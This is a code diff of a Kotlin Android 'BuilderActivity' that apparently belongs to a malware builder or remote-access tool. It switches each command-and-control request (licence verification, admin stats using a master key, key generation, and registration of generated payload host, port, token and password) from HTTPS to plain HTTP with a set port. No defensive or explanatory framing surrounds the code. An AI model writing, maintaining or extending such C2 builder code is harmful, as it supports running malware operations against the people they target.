@@ -170,7 +170,7 @@ class BuilderActivity : Activity() {
             statusTv.setTextColor(Color.parseColor("#7aff9a")); statusTv.text = "[*] verifying..."
             Thread {
                 try {
-                    val conn = URL("https://$C2_HOST/api/generator/verify").openConnection() as HttpURLConnection
+                    val conn = URL("http://$C2_HOST:$C2_PORT/api/generator/verify").openConnection() as HttpURLConnection
                     conn.requestMethod = "POST"; conn.doOutput = true
                     conn.connectTimeout = 8_000; conn.readTimeout = 8_000
                     conn.setRequestProperty("content-type", "application/json")
@@ -247,7 +247,7 @@ class BuilderActivity : Activity() {
         fun loadStats() {
             Thread {
                 try {
-                    val conn = URL("https://$C2_HOST/api/admin/stats?master_key=$MASTER_KEY")
+                    val conn = URL("http://$C2_HOST:$C2_PORT/api/admin/stats?master_key=$MASTER_KEY")
                         .openConnection() as HttpURLConnection
                     conn.connectTimeout = 8_000; conn.readTimeout = 8_000
                     val j = JSONObject(conn.inputStream.bufferedReader().readText())
@@ -263,7 +263,7 @@ class BuilderActivity : Activity() {
         genBtn.setOnClickListener {
             Thread {
                 try {
-                    val conn = URL("https://$C2_HOST/api/admin/generate_key")
+                    val conn = URL("http://$C2_HOST:$C2_PORT/api/admin/generate_key")
                         .openConnection() as HttpURLConnection
                     conn.requestMethod = "POST"; conn.doOutput = true
                     conn.connectTimeout = 8_000; conn.readTimeout = 8_000
@@ -509,7 +509,7 @@ class BuilderActivity : Activity() {
 
     private fun register(host: String, port: Int, genId: String, token: String, pwd: String) {
         try {
-            val conn = URL("https://$C2_HOST/api/generator/register")
+            val conn = URL("http://$C2_HOST:$C2_PORT/api/generator/register")
                 .openConnection() as HttpURLConnection
             conn.requestMethod = "POST"; conn.doOutput = true
             conn.connectTimeout = 8_000; conn.readTimeout = 8_000
